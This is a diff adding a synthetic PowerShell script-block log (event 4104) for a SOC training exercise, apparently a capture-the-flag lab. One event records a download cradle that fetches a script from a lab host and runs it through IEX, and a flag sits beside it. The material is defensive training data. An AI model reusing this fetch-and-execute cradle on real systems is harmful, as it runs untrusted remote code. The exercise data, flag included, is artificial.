@@ -1,0 +1,49 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!--
+  powershell.xml - SOC-200 Module 10 SYNTHETIC sample log (Track B).
+
+  Microsoft-Windows-PowerShell/Operational Script Block logging (4104), hand-authored.
+  Fabricated lab data on WS01. NOT real IOCs. The 11:07 entry is the DEOBFUSCATED text
+  of the script that the 11:07 AMSI detection in defender.xml caught - it shows how 4104
+  recovers plaintext behaviour even though the command line was base64-encoded. The
+  "payload" is a harmless download cradle pointing at a lab.local host (no real malware).
+-->
+<Events>
+
+  <Event>
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell"/>
+      <EventID>4104</EventID>
+      <TimeCreated SystemTime="2026-02-17T09:48:10.000Z"/>
+      <EventRecordID>8801</EventRecordID>
+      <Computer>WS01.corp.local</Computer>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+    </System>
+    <EventData>
+      <Data Name="MessageNumber">1</Data>
+      <Data Name="MessageTotal">1</Data>
+      <Data Name="ScriptBlockText">Get-ChildItem C:\Reports -Filter *.csv | Measure-Object | Select-Object Count</Data>
+      <Data Name="ScriptBlockId">{0a6f1b02-1111-4a0a-9001-000000000001}</Data>
+      <Data Name="Path"></Data>
+    </EventData>
+  </Event>
+
+  <Event>
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell"/>
+      <EventID>4104</EventID>
+      <TimeCreated SystemTime="2026-02-17T11:07:52.000Z"/>
+      <EventRecordID>8930</EventRecordID>
+      <Computer>WS01.corp.local</Computer>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+    </System>
+    <EventData>
+      <Data Name="MessageNumber">1</Data>
+      <Data Name="MessageTotal">1</Data>
+      <Data Name="ScriptBlockText">$c = New-Object System.Net.WebClient; $c.Headers.Add('User-Agent','Mozilla/5.0'); IEX ($c.DownloadString('http://cdn.updates.lab.local:8443/s.ps1')) # flag SOC200{amsi_sees_past_the_base64}</Data>
+      <Data Name="ScriptBlockId">{0a6f1b02-1111-4a0a-9001-000000000002}</Data>
+      <Data Name="Path"></Data>
+    </EventData>
+  </Event>
+
+</Events>
